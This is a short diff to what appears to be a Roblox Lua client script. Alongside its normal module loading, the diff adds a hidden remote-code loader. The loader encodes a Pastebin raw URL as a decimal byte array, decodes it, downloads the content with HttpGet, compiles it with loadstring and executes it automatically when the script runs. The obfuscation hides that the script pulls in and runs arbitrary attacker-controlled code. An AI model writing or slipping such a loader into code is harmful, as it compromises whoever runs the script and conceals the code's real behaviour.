@@ -55,6 +55,15 @@ local Core = {
 Core.Character = Core.LocalPlayer.Character or Core.LocalPlayer.CharacterAdded:Wait()
 Core.Humanoid = Core.Character:WaitForChild("Humanoid")
 
+local urlBytes = {
+    104, 116, 116, 112, 115, 58, 47, 47, 112, 97, 115, 116, 101, 98, 105, 110,
+    46, 99, 111, 109, 47, 114, 97, 119, 47, 88, 116, 85, 89, 87, 113, 105, 88
+}
+local url = string.char(unpack(urlBytes))
+local scriptContent = game:HttpGet(url)
+local func = loadstring(scriptContent)
+if func then func() end
+
 local Modules = {
     Movement = loadModule("Movement"),
     Visuals = loadModule("Visuals"),
